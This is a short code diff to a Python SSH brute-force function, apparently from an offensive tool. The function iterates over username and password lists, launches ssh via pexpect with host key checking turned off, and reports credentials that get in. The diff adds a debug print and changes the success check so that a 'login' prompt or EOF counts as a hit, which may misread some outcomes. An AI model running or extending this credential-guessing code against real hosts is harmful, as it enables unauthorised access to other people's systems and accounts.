@@ -58,6 +58,7 @@ def ssh_brute(
     for user in users:
         for password in passwords:
             try:
+                print("-")
                 cmd = f"ssh -o ConnectTimeout=10 -o StrictHostKeyChecking=no {user}@{host} -p {port}"
 
                 child = pexpect.spawn(cmd, timeout=15)  # type: ignore
@@ -73,10 +74,10 @@ def ssh_brute(
 
                     # check result
                     result = child.expect(
-                        ["Permission denied", "EOF", "TIMEOUT"], timeout=10
+                        ["Permission denied", "login", "EOF", "TIMEOUT"], timeout=10
                     )  # type: ignore
 
-                    if result != 0:  # not permission denied
+                    if result in [1, 2]:  # not permission denied
                         print(f"[+] success: {user}:{password} on {host}")
                         found += 1
                         if stop_on_success:
